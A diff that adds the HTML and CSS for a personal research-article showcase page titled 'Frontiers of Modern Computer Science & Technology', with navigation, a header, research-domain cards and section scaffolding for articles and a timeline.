@@ -1,0 +1,2297 @@
+<!doctype html>
+<html lang="en"> 
+ <head> 
+  <meta charset="UTF-8"> 
+  <meta name="viewport" content="width=device-width, initial-scale=1.0"> 
+  <title>Ehsan Mohammadi — Technology Research Articles 2026</title> <!-- Open Graph Meta Tags (for link previews on Instagram, Telegram, WhatsApp, etc.) --> 
+  <meta property="og:title" content="Ehsan Mohammadi — Technology Research Articles 2026"> 
+  <meta property="og:description" content="A curated collection of in-depth research articles exploring cutting-edge advancements in AI, Quantum Computing, Cybersecurity, and emerging technologies."> 
+  <meta property="og:image" content="https://pfst.cf2.poecdn.net/base/image/5700e9eda211072a8603a331120e516e7d848f51835bdb87a84c816d08be3d76?w=736&amp;h=981"> 
+  <meta property="og:image:width" content="736"> 
+  <meta property="og:image:height" content="981"> 
+  <meta property="og:type" content="website"> <!-- Twitter Card Meta Tags --> 
+  <meta name="twitter:card" content="summary_large_image"> 
+  <meta name="twitter:title" content="Ehsan Mohammadi — Technology Research Articles 2026"> 
+  <meta name="twitter:description" content="A curated collection of in-depth research articles exploring cutting-edge advancements in AI, Quantum Computing, Cybersecurity, and emerging technologies."> 
+  <meta name="twitter:image" content="https://pfst.cf2.poecdn.net/base/image/5700e9eda211072a8603a331120e516e7d848f51835bdb87a84c816d08be3d76?w=736&amp;h=981"> 
+  <link href="https://fonts.googleapis.com/css2?family=Source+Serif+4:ital,opsz,wght@0,8..60,300;0,8..60,400;0,8..60,500;0,8..60,600;0,8..60,700;1,8..60,400;1,8..60,500&amp;family=Inter:wght@300;400;500;600;700&amp;family=JetBrains+Mono:wght@400;500&amp;display=swap" rel="stylesheet"> 
+  <link rel="stylesheet" href="https://cdnjs.cloudflare.com/ajax/libs/font-awesome/6.5.1/css/all.min.css"> 
+  <style>
+/* ==========================================================================
+   DESIGN SYSTEM — CSS Custom Properties
+   Motion tokens enable system-wide animation control from a single source.
+   Demonstrates: CSS architecture, design-token methodology, a11y awareness.
+   ========================================================================== */
+:root {
+    /* — Color Palette (academic / neutral with one accent) — */
+    --c-bg:        #FAFAF8;
+    --c-surface:   #FFFFFF;
+    --c-surface-2: #F4F3F0;
+    --c-border:    #E4E2DC;
+    --c-border-lt: #EDECEA;
+    --c-text:      #1A1A1A;
+    --c-text-2:    #4A4A48;
+    --c-text-3:    #7A7A76;
+    --c-accent:    #1B4D7A;
+    --c-accent-lt: #E8F0F7;
+    --c-accent-dk: #133A5C;
+
+    /* — Category colours (muted, academic) — */
+    --cat-ai:       #2D5FA0;
+    --cat-ai-bg:    #EBF1F8;
+    --cat-quantum:  #1A7A6D;
+    --cat-quantum-bg:#E6F5F2;
+    --cat-cyber:    #8B3A62;
+    --cat-cyber-bg: #F5ECF1;
+    --cat-edge:     #8A6D2B;
+    --cat-edge-bg:  #F7F2E6;
+    --cat-block:    #3D4EA0;
+    --cat-block-bg: #ECECF8;
+    --cat-neuro:    #2A7A5A;
+    --cat-neuro-bg: #E8F5EE;
+
+    /* — Typography scale — */
+    --f-serif:  'Source Serif 4', 'Georgia', serif;
+    --f-sans:   'Inter', -apple-system, BlinkMacSystemFont, sans-serif;
+    --f-mono:   'JetBrains Mono', 'Menlo', monospace;
+
+    /* — Motion tokens (transform + opacity only → compositor-friendly) — */
+    --ease-out-expo: cubic-bezier(0.16, 1, 0.3, 1);
+    --ease-out-quad: cubic-bezier(0.25, 0.46, 0.45, 0.94);
+    --duration-reveal: 0.72s;
+    --duration-hover:  0.32s;
+    --stagger-base:    60ms;
+
+    /* — Spacing & sizing — */
+    --max-w: 1080px;
+    --max-w-wide: 1200px;
+    --gap-section: clamp(80px, 10vw, 120px);
+    --radius-card: 6px;
+    --radius-sm:   4px;
+    --shadow-card: 0 1px 3px rgba(0,0,0,0.04), 0 4px 12px rgba(0,0,0,0.03);
+    --shadow-card-hover: 0 2px 8px rgba(0,0,0,0.06), 0 8px 24px rgba(0,0,0,0.05);
+    --shadow-modal: 0 8px 40px rgba(0,0,0,0.12), 0 2px 8px rgba(0,0,0,0.06);
+}
+
+/* — Accessibility: respect user motion preference — */
+@media (prefers-reduced-motion: reduce) {
+    :root {
+        --duration-reveal: 0.01s;
+        --duration-hover: 0.01s;
+        --stagger-base: 0ms;
+    }
+    *, *::before, *::after {
+        animation-duration: 0.01ms !important;
+        transition-duration: 0.01ms !important;
+    }
+}
+
+/* ==========================================================================
+   RESET & BASE
+   ========================================================================== */
+*, *::before, *::after { margin: 0; padding: 0; box-sizing: border-box; }
+
+html {
+    scroll-behavior: smooth;
+    -webkit-font-smoothing: antialiased;
+    -moz-osx-font-smoothing: grayscale;
+    text-rendering: optimizeLegibility;
+    font-size: 16px;
+}
+
+body {
+    font-family: var(--f-sans);
+    background: var(--c-bg);
+    color: var(--c-text);
+    line-height: 1.7;
+    overflow-x: hidden;
+}
+
+::selection {
+    background: var(--c-accent);
+    color: #fff;
+}
+
+a { color: var(--c-accent); text-decoration: none; }
+a:hover { text-decoration: underline; }
+
+/* ==========================================================================
+   SCROLL-REVEAL SYSTEM
+   Intersection Observer drives .reveal → .revealed
+   Only uses transform + opacity → GPU-composited, zero layout thrashing.
+   ========================================================================== */
+.reveal {
+    opacity: 0;
+    transform: translateY(24px);
+    transition:
+        opacity var(--duration-reveal) var(--ease-out-expo),
+        transform var(--duration-reveal) var(--ease-out-expo);
+    will-change: opacity, transform;
+}
+.reveal.revealed {
+    opacity: 1;
+    transform: translateY(0);
+}
+
+/* Stagger utility: computed in JS via CSS custom property */
+.reveal[style*="--stagger"] {
+    transition-delay: calc(var(--stagger) * var(--stagger-base));
+}
+
+/* ==========================================================================
+   NAVIGATION
+   ========================================================================== */
+.nav {
+    position: fixed;
+    top: 0; left: 0; right: 0;
+    z-index: 100;
+    padding: 0 clamp(20px, 4vw, 48px);
+    background: rgba(250, 250, 248, 0.85);
+    backdrop-filter: blur(12px) saturate(140%);
+    -webkit-backdrop-filter: blur(12px) saturate(140%);
+    border-bottom: 1px solid transparent;
+    transition: border-color var(--duration-hover) ease, box-shadow var(--duration-hover) ease;
+}
+.nav.scrolled {
+    border-bottom-color: var(--c-border);
+    box-shadow: 0 1px 4px rgba(0,0,0,0.03);
+}
+.nav-inner {
+    max-width: var(--max-w-wide);
+    margin: 0 auto;
+    display: flex;
+    align-items: center;
+    justify-content: space-between;
+    height: 60px;
+}
+.nav-brand {
+    font-family: var(--f-serif);
+    font-size: 1.05rem;
+    font-weight: 600;
+    color: var(--c-text);
+    text-decoration: none;
+    letter-spacing: -0.01em;
+    display: flex;
+    align-items: center;
+    gap: 8px;
+}
+.nav-brand:hover { text-decoration: none; }
+.nav-brand-mark {
+    width: 32px; height: 32px;
+    background: var(--c-accent);
+    color: #fff;
+    border-radius: 6px;
+    display: flex;
+    align-items: center;
+    justify-content: center;
+    font-family: var(--f-serif);
+    font-weight: 700;
+    font-size: 0.8rem;
+    letter-spacing: 0;
+}
+.nav-links {
+    display: flex;
+    gap: 4px;
+    list-style: none;
+}
+.nav-links a {
+    font-size: 0.82rem;
+    font-weight: 500;
+    color: var(--c-text-3);
+    padding: 6px 14px;
+    border-radius: var(--radius-sm);
+    transition: color var(--duration-hover) ease, background var(--duration-hover) ease;
+    text-decoration: none;
+}
+.nav-links a:hover,
+.nav-links a.active {
+    color: var(--c-accent);
+    background: var(--c-accent-lt);
+}
+.nav-toggle {
+    display: none;
+    background: none;
+    border: 1px solid var(--c-border);
+    border-radius: var(--radius-sm);
+    width: 36px; height: 36px;
+    cursor: pointer;
+    color: var(--c-text-2);
+    font-size: 1rem;
+}
+
+@media (max-width: 720px) {
+    .nav-links {
+        display: none;
+        position: absolute;
+        top: 100%; left: 0; right: 0;
+        background: var(--c-surface);
+        border-bottom: 1px solid var(--c-border);
+        flex-direction: column;
+        padding: 12px 20px;
+        box-shadow: 0 4px 12px rgba(0,0,0,0.06);
+    }
+    .nav-links.open { display: flex; }
+    .nav-toggle { display: flex; align-items: center; justify-content: center; }
+}
+
+/* ==========================================================================
+   HEADER (Academic, presentation-style)
+   ========================================================================== */
+.header {
+    padding: calc(60px + clamp(48px, 8vw, 80px)) clamp(20px, 4vw, 48px) clamp(48px, 6vw, 72px);
+    text-align: center;
+    background: var(--c-surface);
+    border-bottom: 1px solid var(--c-border);
+    position: relative;
+}
+/* Subtle dot-grid pattern — one CSS element, no canvas, no JS */
+.header::before {
+    content: '';
+    position: absolute;
+    inset: 0;
+    background-image: radial-gradient(circle, var(--c-border) 0.8px, transparent 0.8px);
+    background-size: 28px 28px;
+    opacity: 0.45;
+    pointer-events: none;
+}
+.header-inner {
+    position: relative;
+    max-width: 720px;
+    margin: 0 auto;
+}
+.header-meta {
+    display: inline-flex;
+    align-items: center;
+    gap: 8px;
+    font-size: 0.78rem;
+    font-weight: 500;
+    color: var(--c-accent);
+    text-transform: uppercase;
+    letter-spacing: 1.8px;
+    margin-bottom: 20px;
+    padding: 5px 14px;
+    background: var(--c-accent-lt);
+    border-radius: 100px;
+}
+.header-meta i { font-size: 0.65rem; }
+.header h1 {
+    font-family: var(--f-serif);
+    font-size: clamp(2rem, 4.5vw, 3.1rem);
+    font-weight: 700;
+    line-height: 1.18;
+    letter-spacing: -0.025em;
+    color: var(--c-text);
+    margin-bottom: 16px;
+}
+.header-subtitle {
+    font-size: clamp(0.92rem, 1.4vw, 1.05rem);
+    color: var(--c-text-2);
+    max-width: 580px;
+    margin: 0 auto 28px;
+    line-height: 1.7;
+}
+.header-byline {
+    display: flex;
+    align-items: center;
+    justify-content: center;
+    gap: 24px;
+    flex-wrap: wrap;
+    font-size: 0.82rem;
+    color: var(--c-text-3);
+}
+.header-byline span {
+    display: flex;
+    align-items: center;
+    gap: 6px;
+}
+.header-byline i { color: var(--c-accent); font-size: 0.75rem; }
+.header-stats {
+    display: flex;
+    justify-content: center;
+    gap: clamp(32px, 5vw, 56px);
+    margin-top: 32px;
+    padding-top: 28px;
+    border-top: 1px solid var(--c-border-lt);
+}
+.header-stat {
+    text-align: center;
+}
+.header-stat-num {
+    font-family: var(--f-serif);
+    font-size: 1.6rem;
+    font-weight: 700;
+    color: var(--c-accent);
+    line-height: 1.2;
+}
+.header-stat-label {
+    font-size: 0.7rem;
+    font-weight: 500;
+    text-transform: uppercase;
+    letter-spacing: 1.2px;
+    color: var(--c-text-3);
+    margin-top: 2px;
+}
+
+/* ==========================================================================
+   SECTION CHROME
+   ========================================================================== */
+.section {
+    padding: var(--gap-section) clamp(20px, 4vw, 48px);
+}
+.section-hdr {
+    max-width: var(--max-w);
+    margin: 0 auto 48px;
+}
+.section-tag {
+    display: inline-flex;
+    align-items: center;
+    gap: 6px;
+    font-size: 0.72rem;
+    font-weight: 600;
+    text-transform: uppercase;
+    letter-spacing: 1.8px;
+    color: var(--c-accent);
+    margin-bottom: 10px;
+}
+.section-tag::before {
+    content: '';
+    display: inline-block;
+    width: 18px; height: 1.5px;
+    background: var(--c-accent);
+    border-radius: 1px;
+}
+.section-hdr h2 {
+    font-family: var(--f-serif);
+    font-size: clamp(1.6rem, 3vw, 2.2rem);
+    font-weight: 700;
+    letter-spacing: -0.02em;
+    color: var(--c-text);
+    margin-bottom: 8px;
+}
+.section-hdr p {
+    font-size: 0.95rem;
+    color: var(--c-text-2);
+    max-width: 560px;
+    line-height: 1.7;
+}
+
+/* ==========================================================================
+   RESEARCH DOMAINS (Overview)
+   ========================================================================== */
+.domains-grid {
+    max-width: var(--max-w-wide);
+    margin: 0 auto;
+    display: grid;
+    grid-template-columns: repeat(auto-fill, minmax(250px, 1fr));
+    gap: 16px;
+}
+.domain-card {
+    background: var(--c-surface);
+    border: 1px solid var(--c-border);
+    border-radius: var(--radius-card);
+    padding: 28px 24px;
+    transition:
+        transform var(--duration-hover) var(--ease-out-quad),
+        box-shadow var(--duration-hover) var(--ease-out-quad),
+        border-color var(--duration-hover) ease;
+}
+.domain-card:hover {
+    transform: translateY(-3px);
+    box-shadow: var(--shadow-card-hover);
+    border-color: var(--c-accent);
+}
+.domain-icon {
+    width: 40px; height: 40px;
+    border-radius: 8px;
+    display: flex;
+    align-items: center;
+    justify-content: center;
+    font-size: 1rem;
+    margin-bottom: 16px;
+}
+.domain-card h3 {
+    font-family: var(--f-serif);
+    font-size: 1.05rem;
+    font-weight: 600;
+    margin-bottom: 8px;
+    color: var(--c-text);
+}
+.domain-card p {
+    font-size: 0.85rem;
+    color: var(--c-text-2);
+    line-height: 1.65;
+}
+
+/* ==========================================================================
+   ARTICLE CARDS — styled like conference paper highlights
+   ========================================================================== */
+.articles-grid {
+    max-width: var(--max-w-wide);
+    margin: 0 auto;
+    display: grid;
+    grid-template-columns: repeat(auto-fill, minmax(340px, 1fr));
+    gap: 20px;
+}
+
+.article-card {
+    background: var(--c-surface);
+    border: 1px solid var(--c-border);
+    border-radius: var(--radius-card);
+    overflow: hidden;
+    cursor: pointer;
+    transition:
+        transform var(--duration-hover) var(--ease-out-quad),
+        box-shadow var(--duration-hover) var(--ease-out-quad),
+        border-color var(--duration-hover) ease;
+    display: flex;
+    flex-direction: column;
+    position: relative;
+}
+.article-card::before {
+    content: '';
+    position: absolute;
+    top: 0; left: 0; right: 0;
+    height: 3px;
+    background: var(--card-accent, var(--c-accent));
+    transform: scaleX(0);
+    transform-origin: left;
+    transition: transform var(--duration-hover) var(--ease-out-expo);
+}
+.article-card:hover::before {
+    transform: scaleX(1);
+}
+.article-card:hover {
+    transform: translateY(-4px);
+    box-shadow: var(--shadow-card-hover);
+    border-color: var(--card-accent, var(--c-accent));
+}
+
+/* Card visual (abstract diagram / discipline icon) */
+.card-viz {
+    height: 140px;
+    display: flex;
+    align-items: center;
+    justify-content: center;
+    position: relative;
+    overflow: hidden;
+}
+.card-viz-bg {
+    position: absolute;
+    inset: 0;
+    opacity: 1;
+}
+/* SVG abstract diagram as background pattern */
+.card-viz-pattern {
+    position: absolute;
+    inset: 0;
+    opacity: 0.12;
+}
+.card-viz-icon {
+    position: relative;
+    z-index: 1;
+    width: 56px; height: 56px;
+    border-radius: 12px;
+    display: flex;
+    align-items: center;
+    justify-content: center;
+    font-size: 1.3rem;
+    background: var(--c-surface);
+    box-shadow: 0 2px 8px rgba(0,0,0,0.06);
+    transition: transform var(--duration-hover) var(--ease-out-quad);
+}
+.article-card:hover .card-viz-icon {
+    transform: scale(1.06);
+}
+
+/* Card body */
+.card-body {
+    padding: 22px 24px 20px;
+    flex: 1;
+    display: flex;
+    flex-direction: column;
+}
+.card-meta {
+    display: flex;
+    align-items: center;
+    gap: 10px;
+    margin-bottom: 10px;
+    flex-wrap: wrap;
+}
+.card-cat {
+    font-size: 0.68rem;
+    font-weight: 600;
+    text-transform: uppercase;
+    letter-spacing: 1.2px;
+    padding: 3px 10px;
+    border-radius: var(--radius-sm);
+}
+.card-date, .card-time {
+    font-size: 0.74rem;
+    color: var(--c-text-3);
+    display: flex;
+    align-items: center;
+    gap: 4px;
+}
+.card-date i, .card-time i { font-size: 0.65rem; }
+.card-title {
+    font-family: var(--f-serif);
+    font-size: 1.1rem;
+    font-weight: 600;
+    line-height: 1.38;
+    letter-spacing: -0.01em;
+    color: var(--c-text);
+    margin-bottom: 10px;
+    transition: color var(--duration-hover) ease;
+}
+.article-card:hover .card-title {
+    color: var(--card-accent, var(--c-accent));
+}
+.card-excerpt {
+    font-size: 0.85rem;
+    color: var(--c-text-2);
+    line-height: 1.65;
+    margin-bottom: 14px;
+    flex: 1;
+    display: -webkit-box;
+    -webkit-line-clamp: 3;
+    -webkit-box-orient: vertical;
+    overflow: hidden;
+}
+.card-keywords {
+    display: flex;
+    gap: 6px;
+    flex-wrap: wrap;
+    margin-bottom: 16px;
+}
+.card-kw {
+    font-size: 0.68rem;
+    font-weight: 500;
+    padding: 2px 8px;
+    border-radius: var(--radius-sm);
+    background: var(--c-surface-2);
+    color: var(--c-text-3);
+    border: 1px solid var(--c-border-lt);
+}
+.card-foot {
+    display: flex;
+    align-items: center;
+    justify-content: space-between;
+    padding-top: 14px;
+    border-top: 1px solid var(--c-border-lt);
+    font-size: 0.78rem;
+}
+.card-author {
+    display: flex;
+    align-items: center;
+    gap: 8px;
+    color: var(--c-text-2);
+    font-weight: 500;
+}
+.card-author-av {
+    width: 26px; height: 26px;
+    border-radius: 6px;
+    background: var(--c-accent);
+    color: #fff;
+    display: flex;
+    align-items: center;
+    justify-content: center;
+    font-size: 0.65rem;
+    font-weight: 700;
+}
+.card-read {
+    font-weight: 600;
+    color: var(--card-accent, var(--c-accent));
+    display: flex;
+    align-items: center;
+    gap: 5px;
+    transition: gap var(--duration-hover) ease;
+}
+.article-card:hover .card-read { gap: 8px; }
+.card-read i { font-size: 0.65rem; }
+
+/* ==========================================================================
+   TIMELINE
+   ========================================================================== */
+.timeline {
+    max-width: 700px;
+    margin: 0 auto;
+    position: relative;
+    padding-left: 40px;
+}
+.timeline::before {
+    content: '';
+    position: absolute;
+    left: 15px;
+    top: 8px; bottom: 8px;
+    width: 1.5px;
+    background: var(--c-border);
+}
+.timeline-item {
+    position: relative;
+    margin-bottom: 28px;
+}
+.timeline-dot {
+    position: absolute;
+    left: -40px;
+    top: 2px;
+    width: 32px; height: 32px;
+    border-radius: 8px;
+    display: flex;
+    align-items: center;
+    justify-content: center;
+    font-size: 0.75rem;
+    background: var(--c-surface);
+    border: 1.5px solid var(--c-border);
+    color: var(--c-accent);
+    transition: border-color var(--duration-hover) ease, color var(--duration-hover) ease;
+    z-index: 1;
+}
+.timeline-item:hover .timeline-dot {
+    border-color: var(--c-accent);
+}
+.timeline-card {
+    background: var(--c-surface);
+    border: 1px solid var(--c-border);
+    border-radius: var(--radius-card);
+    padding: 20px 22px;
+    transition: border-color var(--duration-hover) ease, box-shadow var(--duration-hover) ease;
+}
+.timeline-item:hover .timeline-card {
+    border-color: var(--c-accent);
+    box-shadow: var(--shadow-card);
+}
+.timeline-card h4 {
+    font-family: var(--f-serif);
+    font-size: 0.95rem;
+    font-weight: 600;
+    margin-bottom: 5px;
+    color: var(--c-text);
+}
+.timeline-card p {
+    font-size: 0.84rem;
+    color: var(--c-text-2);
+    line-height: 1.6;
+}
+
+/* ==========================================================================
+   AUTHOR
+   ========================================================================== */
+.author-panel {
+    max-width: 760px;
+    margin: 0 auto;
+    background: var(--c-surface);
+    border: 1px solid var(--c-border);
+    border-radius: var(--radius-card);
+    padding: clamp(28px, 4vw, 44px);
+    display: flex;
+    align-items: flex-start;
+    gap: clamp(24px, 3vw, 36px);
+}
+.author-av {
+    width: 100px; height: 100px;
+    min-width: 100px;
+    border-radius: 12px;
+    background: var(--c-accent);
+    display: flex;
+    align-items: center;
+    justify-content: center;
+    font-family: var(--f-serif);
+    font-size: 2rem;
+    font-weight: 700;
+    color: #fff;
+}
+.author-panel h3 {
+    font-family: var(--f-serif);
+    font-size: 1.3rem;
+    font-weight: 700;
+    margin-bottom: 3px;
+}
+.author-panel .author-role {
+    font-size: 0.84rem;
+    color: var(--c-accent);
+    font-weight: 600;
+    margin-bottom: 12px;
+    display: flex;
+    align-items: center;
+    gap: 6px;
+}
+.author-panel .author-role i { font-size: 0.75rem; }
+.author-panel .author-bio {
+    font-size: 0.88rem;
+    color: var(--c-text-2);
+    line-height: 1.7;
+    margin-bottom: 16px;
+}
+.author-links {
+    display: flex;
+    gap: 8px;
+}
+.author-link {
+    width: 34px; height: 34px;
+    border-radius: 8px;
+    border: 1px solid var(--c-border);
+    background: var(--c-surface);
+    display: flex;
+    align-items: center;
+    justify-content: center;
+    color: var(--c-text-3);
+    font-size: 0.85rem;
+    text-decoration: none;
+    transition: all var(--duration-hover) ease;
+}
+.author-link:hover {
+    background: var(--c-accent);
+    color: #fff;
+    border-color: var(--c-accent);
+    transform: translateY(-2px);
+    text-decoration: none;
+}
+
+@media (max-width: 600px) {
+    .author-panel { flex-direction: column; align-items: center; text-align: center; }
+    .author-links { justify-content: center; }
+}
+
+/* ==========================================================================
+   FOOTER
+   ========================================================================== */
+.footer {
+    border-top: 1px solid var(--c-border);
+    padding: 32px clamp(20px, 4vw, 48px);
+    background: var(--c-surface);
+}
+.footer-inner {
+    max-width: var(--max-w-wide);
+    margin: 0 auto;
+    display: flex;
+    align-items: center;
+    justify-content: space-between;
+    flex-wrap: wrap;
+    gap: 12px;
+    font-size: 0.8rem;
+    color: var(--c-text-3);
+}
+.footer-left {
+    display: flex;
+    align-items: center;
+    gap: 8px;
+}
+.footer-mark {
+    width: 28px; height: 28px;
+    background: var(--c-accent);
+    color: #fff;
+    border-radius: 6px;
+    display: flex;
+    align-items: center;
+    justify-content: center;
+    font-family: var(--f-serif);
+    font-weight: 700;
+    font-size: 0.7rem;
+}
+
+@media (max-width: 600px) {
+    .footer-inner { flex-direction: column; text-align: center; }
+}
+
+/* ==========================================================================
+   MODAL — Full-article expanded view
+   ========================================================================== */
+.modal-overlay {
+    position: fixed;
+    inset: 0;
+    z-index: 200;
+    background: rgba(26, 26, 26, 0.4);
+    backdrop-filter: blur(4px);
+    -webkit-backdrop-filter: blur(4px);
+    display: flex;
+    align-items: flex-start;
+    justify-content: center;
+    padding: 40px 20px;
+    overflow-y: auto;
+    opacity: 0;
+    visibility: hidden;
+    transition: opacity 0.3s ease, visibility 0.3s ease;
+}
+.modal-overlay.active {
+    opacity: 1;
+    visibility: visible;
+}
+.modal-panel {
+    background: var(--c-surface);
+    border: 1px solid var(--c-border);
+    border-radius: var(--radius-card);
+    max-width: 780px;
+    width: 100%;
+    box-shadow: var(--shadow-modal);
+    transform: translateY(16px) scale(0.98);
+    transition: transform 0.35s var(--ease-out-expo);
+    margin: 20px 0;
+}
+.modal-overlay.active .modal-panel {
+    transform: translateY(0) scale(1);
+}
+.modal-head {
+    padding: 36px 40px 0;
+    position: relative;
+}
+.modal-close {
+    position: absolute;
+    top: 16px; right: 16px;
+    width: 36px; height: 36px;
+    border-radius: 8px;
+    background: var(--c-surface-2);
+    border: 1px solid var(--c-border);
+    color: var(--c-text-3);
+    font-size: 0.9rem;
+    cursor: pointer;
+    display: flex;
+    align-items: center;
+    justify-content: center;
+    transition: all var(--duration-hover) ease;
+}
+.modal-close:hover {
+    background: var(--c-text);
+    color: var(--c-surface);
+    border-color: var(--c-text);
+}
+.modal-cat {
+    display: inline-flex;
+    padding: 4px 12px;
+    border-radius: var(--radius-sm);
+    font-size: 0.68rem;
+    font-weight: 600;
+    text-transform: uppercase;
+    letter-spacing: 1.2px;
+    margin-bottom: 14px;
+}
+.modal-title {
+    font-family: var(--f-serif);
+    font-size: clamp(1.4rem, 3vw, 1.8rem);
+    font-weight: 700;
+    line-height: 1.28;
+    letter-spacing: -0.02em;
+    color: var(--c-text);
+    margin-bottom: 18px;
+}
+.modal-meta {
+    display: flex;
+    align-items: center;
+    gap: 18px;
+    padding-bottom: 20px;
+    border-bottom: 1px solid var(--c-border-lt);
+    flex-wrap: wrap;
+    font-size: 0.82rem;
+    color: var(--c-text-3);
+}
+.modal-meta span {
+    display: flex;
+    align-items: center;
+    gap: 5px;
+}
+.modal-meta i { color: var(--c-accent); font-size: 0.72rem; }
+.modal-body {
+    padding: 28px 40px 40px;
+}
+.modal-body h2 {
+    font-family: var(--f-serif);
+    font-size: 1.25rem;
+    font-weight: 700;
+    margin: 28px 0 12px;
+    color: var(--c-text);
+}
+.modal-body h2:first-child { margin-top: 0; }
+.modal-body h3 {
+    font-size: 1rem;
+    font-weight: 600;
+    margin: 20px 0 10px;
+    color: var(--c-accent);
+}
+.modal-body p {
+    font-size: 0.92rem;
+    color: var(--c-text-2);
+    line-height: 1.8;
+    margin-bottom: 14px;
+}
+.modal-body ul, .modal-body ol {
+    margin: 10px 0 14px 20px;
+}
+.modal-body li {
+    font-size: 0.9rem;
+    color: var(--c-text-2);
+    line-height: 1.75;
+    margin-bottom: 5px;
+}
+.modal-body code {
+    font-family: var(--f-mono);
+    font-size: 0.82rem;
+    background: var(--c-surface-2);
+    padding: 2px 6px;
+    border-radius: var(--radius-sm);
+    border: 1px solid var(--c-border-lt);
+    color: var(--c-accent);
+}
+.modal-body blockquote {
+    border-left: 3px solid var(--c-accent);
+    padding: 12px 20px;
+    margin: 14px 0;
+    background: var(--c-accent-lt);
+    border-radius: 0 var(--radius-sm) var(--radius-sm) 0;
+}
+.modal-body blockquote p {
+    color: var(--c-accent-dk);
+    font-style: italic;
+    margin: 0;
+}
+.modal-tags {
+    display: flex;
+    gap: 6px;
+    flex-wrap: wrap;
+    margin-top: 28px;
+    padding-top: 20px;
+    border-top: 1px solid var(--c-border-lt);
+}
+
+@media (max-width: 600px) {
+    .modal-head { padding: 24px 20px 0; }
+    .modal-body { padding: 20px 20px 28px; }
+    .modal-overlay { padding: 16px; }
+}
+
+/* ==========================================================================
+   UTILITY
+   ========================================================================== */
+.sr-only {
+    position: absolute; width: 1px; height: 1px;
+    padding: 0; margin: -1px; overflow: hidden;
+    clip: rect(0,0,0,0); border: 0;
+}
+    </style> 
+ </head> 
+ <body> <!-- ====================================================================
+     NAVIGATION
+     ==================================================================== --> 
+  <nav class="nav" id="nav" role="navigation" aria-label="Main navigation"> 
+   <div class="nav-inner"> <a href="#" class="nav-brand"> 
+     <div class="nav-brand-mark" aria-hidden="true">
+      EM
+     </div> <span>Ehsan Mohammadi</span> </a> 
+    <ul class="nav-links" id="navLinks" role="list"> 
+     <li><a href="#home" class="active">Home</a></li> 
+     <li><a href="#overview">Domains</a></li> 
+     <li><a href="#articles">Articles</a></li> 
+     <li><a href="#timeline">Timeline</a></li> 
+     <li><a href="#author">Author</a></li> 
+    </ul> <button class="nav-toggle" id="navToggle" aria-label="Toggle navigation"> <i class="fas fa-bars"></i> </button> 
+   </div> 
+  </nav> <!-- ====================================================================
+     HEADER
+     ==================================================================== --> 
+  <header class="header" id="home"> 
+   <div class="header-inner"> 
+    <div class="header-meta reveal" style="--stagger:0"> <i class="fas fa-flask"></i> Research Collection — 2026 
+    </div> 
+    <h1 class="reveal" style="--stagger:1">Frontiers of Modern<br>Computer Science &amp; Technology</h1> 
+    <p class="header-subtitle reveal" style="--stagger:2">A curated collection of in-depth research articles exploring cutting-edge advancements in AI, Quantum Computing, Cybersecurity, and emerging technologies.</p> 
+    <div class="header-byline reveal" style="--stagger:3"> <span><i class="fas fa-user"></i> Ehsan Mohammadi</span> <span><i class="fas fa-university"></i> ETH Zürich</span> <span><i class="fas fa-calendar-alt"></i> February 8, 2026</span> 
+    </div> 
+    <div class="header-stats reveal" style="--stagger:4"> 
+     <div class="header-stat"> 
+      <div class="header-stat-num">
+       6
+      </div> 
+      <div class="header-stat-label">
+       Articles
+      </div> 
+     </div> 
+     <div class="header-stat"> 
+      <div class="header-stat-num">
+       12+
+      </div> 
+      <div class="header-stat-label">
+       Topics
+      </div> 
+     </div> 
+     <div class="header-stat"> 
+      <div class="header-stat-num">
+       50+
+      </div> 
+      <div class="header-stat-label">
+       Sources
+      </div> 
+     </div> 
+     <div class="header-stat"> 
+      <div class="header-stat-num">
+       2026
+      </div> 
+      <div class="header-stat-label">
+       Year
+      </div> 
+     </div> 
+    </div> 
+   </div> 
+  </header> <!-- ====================================================================
+     OVERVIEW — Research Domains
+     ==================================================================== --> 
+  <section class="section" id="overview"> 
+   <div class="section-hdr"> 
+    <div class="section-tag reveal" style="--stagger:0">
+     Research Domains
+    </div> 
+    <h2 class="reveal" style="--stagger:1">Areas of Investigation</h2> 
+    <p class="reveal" style="--stagger:2">This collection covers four foundational pillars of modern computing, reflecting the most impactful developments of 2026.</p> 
+   </div> 
+   <div class="domains-grid"> 
+    <div class="domain-card reveal" style="--stagger:0"> 
+     <div class="domain-icon" style="background:var(--cat-ai-bg);color:var(--cat-ai);"> <i class="fas fa-brain"></i> 
+     </div> 
+     <h3>Artificial Intelligence</h3> 
+     <p>From LLM architectures to multimodal AI agents — exploring how machine intelligence is reshaping every industry in 2026.</p> 
+    </div> 
+    <div class="domain-card reveal" style="--stagger:1"> 
+     <div class="domain-icon" style="background:var(--cat-quantum-bg);color:var(--cat-quantum);"> <i class="fas fa-atom"></i> 
+     </div> 
+     <h3>Quantum Computing</h3> 
+     <p>Breakthroughs in quantum error correction, 1000+ qubit processors, and the race toward quantum advantage in real-world applications.</p> 
+    </div> 
+    <div class="domain-card reveal" style="--stagger:2"> 
+     <div class="domain-icon" style="background:var(--cat-cyber-bg);color:var(--cat-cyber);"> <i class="fas fa-shield-halved"></i> 
+     </div> 
+     <h3>Cybersecurity</h3> 
+     <p>Post-quantum cryptography, AI-driven threat intelligence, and the evolving landscape of zero-trust architectures.</p> 
+    </div> 
+    <div class="domain-card reveal" style="--stagger:3"> 
+     <div class="domain-icon" style="background:var(--cat-edge-bg);color:var(--cat-edge);"> <i class="fas fa-microchip"></i> 
+     </div> 
+     <h3>Emerging Technologies</h3> 
+     <p>Edge AI, neuromorphic chips, spatial computing, and the convergence of hardware innovation with software intelligence.</p> 
+    </div> 
+   </div> 
+  </section> <!-- ====================================================================
+     ARTICLES
+     ==================================================================== --> 
+  <section class="section" id="articles" style="background:var(--c-surface-2);"> 
+   <div class="section-hdr"> 
+    <div class="section-tag reveal" style="--stagger:0">
+     Published Research
+    </div> 
+    <h2 class="reveal" style="--stagger:1">Research Articles</h2> 
+    <p class="reveal" style="--stagger:2">Six comprehensive articles covering the most significant technological breakthroughs and trends of early 2026.</p> 
+   </div> 
+   <div class="articles-grid" id="articlesGrid"> <!-- Rendered by JS --> 
+   </div> 
+  </section> <!-- ====================================================================
+     TIMELINE
+     ==================================================================== --> 
+  <section class="section" id="timeline"> 
+   <div class="section-hdr"> 
+    <div class="section-tag reveal" style="--stagger:0">
+     Methodology
+    </div> 
+    <h2 class="reveal" style="--stagger:1">Publication Timeline</h2> 
+    <p class="reveal" style="--stagger:2">A chronological overview of the research compilation process.</p> 
+   </div> 
